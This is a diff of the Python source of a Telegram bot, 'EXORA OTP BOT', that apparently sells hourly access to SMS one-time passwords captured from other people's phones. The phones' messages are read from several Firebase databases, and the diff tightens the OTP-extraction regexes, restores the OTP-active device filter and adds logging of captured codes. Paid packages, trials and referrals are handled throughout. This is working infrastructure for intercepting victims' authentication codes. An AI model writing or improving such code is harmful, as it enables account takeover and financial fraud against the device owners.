@@ -4,9 +4,9 @@
 EXORA OTP BOT — ROYAL GOLD FINAL
 - Sequential message flow (no edit/delete)
 - Strict Force Join + Captcha
-- OTP-active devices only
+- OTP-active devices only (original logic restored)
 - Device UI (ERA style) + Royal Gold theme
-- 15 min trial, 30 min/refer (0.5h), 10 min session
+- 15 min trial, 30 min/refer, 10 min session
 - Hours-based packages, UPI QR + Admin Approve/Reject
 - OTP-only alert filter + OTP group forward
 """
@@ -67,7 +67,6 @@ REFERRAL_MINUTES = 30
 REFERRAL_SECONDS = REFERRAL_MINUTES * 60
 GIFT_ACCESS_MAX_HOURS = 24 * 365
 
-# Packages in HOURS (no minutes, no stars, no limit)
 DEFAULT_PACKAGES = {
     "2h": {"hours": 2, "price": 40,  "label": "2 Hours"},
     "4h": {"hours": 4, "price": 85,  "label": "4 Hours"},
@@ -630,20 +629,36 @@ def _extract_msg_time(m: dict, fallback_key: str = "") -> str:
     return "Unknown"
 
 
+# ============================================================
+# IMPROVED OTP EXTRACTION (NO N/A, NO CASHBACK FALSE POSITIVE)
+# ============================================================
 def _extract_otp(body: str) -> Optional[str]:
     if not body:
         return None
     text = str(body).replace("\u200b", " ").replace("\u00a0", " ")
-    patterns = [
-        r'\b(?:OTP|code|verification|verify|login|passcode)\D{0,20}(\d{4,8})\b',
-        r'\b(\d{4,8})\b(?:\D{0,20})(?:OTP|code|verification|verify|login)\b',
-    ]
-    for pat in patterns:
-        m = re.search(pat, text, re.IGNORECASE)
-        if m:
-            c = m.group(1)
-            if c and c.isdigit() and 4 <= len(c) <= 8:
-                return c
+    # Remove URLs, currency amounts, and account numbers so they don't false-match
+    clean = re.sub(r'(?:https?://|www\.|bit\.ly/)\S+', ' ', text, flags=re.I)
+    clean = re.sub(r'(?:rs\.?|inr|₹)\s*\d+(?:\.\d+)?', ' ', clean, flags=re.I)
+    clean = re.sub(r'\ba/?c\s*[\(:]?\s*\d+\b', ' ', clean, flags=re.I)
+
+    kw = (
+        r'(?:otp|o\.t\.p|one[\s\-]?time(?:\s+(?:password|code|pin))?|'
+        r'verification(?:\s+code)?|verify|passcode|login\s*(?:code|otp)?|'
+        r'security\s+code|auth(?:entication)?\s+code|confirmation\s+code|'
+        r'\bcode\b)'
+    )
+    # Keyword then code (within 40 non-digits)
+    m = re.search(rf'{kw}\D{{0,40}}?(\d{{4,8}})\b', clean, re.IGNORECASE)
+    if m:
+        c = m.group(1)
+        if c and c.isdigit() and 4 <= len(c) <= 8:
+            return c
+    # Code then keyword (within 40 non-digits)
+    m = re.search(rf'\b(\d{{4,8}})\b\D{{0,40}}?{kw}', clean, re.IGNORECASE)
+    if m:
+        c = m.group(1)
+        if c and c.isdigit() and 4 <= len(c) <= 8:
+            return c
     return None
 
 
@@ -669,7 +684,7 @@ def extract_phone_from_messages(msgs) -> Optional[str]:
 
 
 # ============================================================
-# FIREBASE FETCH (OTP-active devices only)
+# FIREBASE FETCH (ORIGINAL OTP-ACTIVE LOGIC RESTORED)
 # ============================================================
 async def _try_fetch_clients(session, fb_url: str):
     data, status, _ = await fb_get_json(session, build_fb_endpoint(fb_url, ""))
@@ -710,7 +725,6 @@ async def _fetch_phone_lookup(session, fb_url: str, cid: str):
 
 
 def _has_recent_otp_activity(messages_node, cid: str) -> bool:
-    """Check if device has recent OTP/SMS activity (last window)."""
     if not isinstance(messages_node, dict):
         return False
     m_data = messages_node.get(cid) or messages_node.get(str(cid))
@@ -720,10 +734,8 @@ def _has_recent_otp_activity(messages_node, cid: str) -> bool:
     now = time.time()
     for ts_key, m in pairs:
         body = _extract_msg_body(m)
-        # Check OTP content
         if _extract_otp(body):
             return True
-        # Check timestamp recency
         ts_val = None
         if isinstance(m, dict):
             for k in ("time", "timestamp", "receivedTime", "sentTime",
@@ -788,10 +800,8 @@ async def fetch_devices_from_one(fb_url: str, fb_tag: str,
                 if not only_online and is_online:
                     continue
 
-                # OTP-active filter (sirf wahi devices jinki OTP aa rahi hai)
-                # Agar root messages node available nahi hai (bad i DB / root denied),
-                # toh filter skip karo taaki online devices dikhein.
-                if only_otp_active and messages_node:
+                # ORIGINAL STRICT OTP-ACTIVE FILTER (restored)
+                if only_otp_active:
                     if not _has_recent_otp_activity(messages_node, cid_s):
                         continue
 
@@ -1049,7 +1059,7 @@ def touch_sms_monitor(uid: int):
 
 
 # ============================================================
-# FORCE JOIN + CAPTCHA (STRICT — saare channels join zaroori)
+# FORCE JOIN + CAPTCHA
 # ============================================================
 def _is_member_status(status: str) -> bool:
     return status in {"member", "administrator", "creator"}
@@ -1213,7 +1223,7 @@ def payment_kb(plan_key: str) -> InlineKeyboardMarkup:
 
 
 # ============================================================
-# ACCESS MIDDLEWARE (Royal Gold Expired Screen)
+# ACCESS MIDDLEWARE
 # ============================================================
 async def require_access_or_send(update: Update, context: ContextTypes.DEFAULT_TYPE,
                                   *, chat_id: int = None) -> bool:
@@ -1258,7 +1268,6 @@ async def require_access_or_send(update: Update, context: ContextTypes.DEFAULT_T
             return False
 
     if uid not in ADMIN_IDS and not has_access(uid):
-        # Naya user? Pehli baar 15 min free trial auto-grant karo
         if claim_new_user_trial(uid):
             await send_blockquote(
                 bot, chat_id,
@@ -1408,7 +1417,7 @@ async def captcha_input(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
 
 # ============================================================
-# SMS MONITOR (OTP-ONLY + DUP FIX + GROUP FORWARD)
+# SMS MONITOR (STRICT OTP-ONLY, NO N/A)
 # ============================================================
 def _msg_fingerprint(ts_key: str, m: dict) -> str:
     sender = _extract_msg_sender(m)
@@ -1504,12 +1513,14 @@ async def _sms_monitor_loop(bot, uid: int, chat_id: int, device_id: str,
                     continue
                 body = _extract_msg_body(m) or ""
                 otp = _extract_otp(body)
-                # OTP-only filter: promo/ad skip
+                # STRICT OTP-ONLY FILTER: non-OTP (promo/cashback) skip
                 if not otp:
                     seen_fingerprints.add(fp)
                     continue
                 sender = _extract_msg_sender(m)
                 dev_info = user_sessions.get(uid, {}).get("devices", {}).get(device_id, {})
+                if not dev_info:
+                    dev_info = _all_valid_devices().get(device_id, {})
                 phone = dev_info.get("phone") or real_cid
                 time_line = _format_otp_time_block(m, ts_key, tag)
 
@@ -1521,6 +1532,7 @@ async def _sms_monitor_loop(bot, uid: int, chat_id: int, device_id: str,
                     f"{body}\n\n"
                     f"🔑 𝐎𝐓𝐏 𝐂𝐎𝐃𝐄 » {otp}\n⚡"
                 )
+                logger.info("[OTP FOUND] uid=%s device=%s otp=%s", uid, device_id, otp)
                 await send_blockquote(bot, chat_id, otp_block)
                 seen_fingerprints.add(fp)
 
@@ -1587,7 +1599,7 @@ def _find_fb_url_by_tag(tag: str) -> Optional[str]:
 
 
 # ============================================================
-# DEVICES UI (ERA STYLE + ROYAL GOLD)
+# DEVICES UI
 # ============================================================
 def _all_valid_devices() -> Dict[str, dict]:
     devs = dict(global_device_cache.get("devices") or {})
@@ -1660,6 +1672,13 @@ async def my_devices_callback(update: Update, context: ContextTypes.DEFAULT_TYPE
         if not devs:
             await refresh_global_device_cache()
             devs = _all_valid_devices()
+        # ORIGINAL FALLBACK FETCH (restored)
+        if not devs and global_fb_list:
+            devs = await fetch_devices_all_firebases(
+                global_fb_list, only_online=True, only_otp_active=True)
+            if devs:
+                global_device_cache["devices"] = devs
+                _save_global_device_cache(global_device_cache)
 
         if not devs:
             online_total = int(global_device_cache.get("online_count", 0) or 0)
@@ -1814,7 +1833,6 @@ async def _show_device_panel(context, uid: int, chat_id: int,
         [styled_button("↩ BACK TO DEVICE LIST", f"devpage:{page}", "danger")],
     ])
 
-    # Message first (instant response), monitor after
     await send_blockquote(context.bot, chat_id, text, reply_markup=kb)
 
     stop_sms_monitor(uid)
@@ -1931,8 +1949,6 @@ async def refer_earn_callback(update: Update, context: ContextTypes.DEFAULT_TYPE
 
 async def copy_reflink_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
     q = update.callback_query
-    # Telegram bots clipboard access nahi kar sakte — link message me <code> me hai
-    # (tap karke copy hota hai). Button sirf confirmation toast deta hai.
     await q.answer("✅ Link copied!", show_alert=False)
 
 
@@ -2233,7 +2249,7 @@ async def back_main_callback(update: Update, context: ContextTypes.DEFAULT_TYPE)
 
 
 # ============================================================
-# ADMIN PANEL (Royal Gold)
+# ADMIN PANEL
 # ============================================================
 def admin_panel_kb() -> InlineKeyboardMarkup:
     maint = "🔴 MAINTENANCE ON" if maintenance_mode else "🟢 MAINTENANCE OFF"
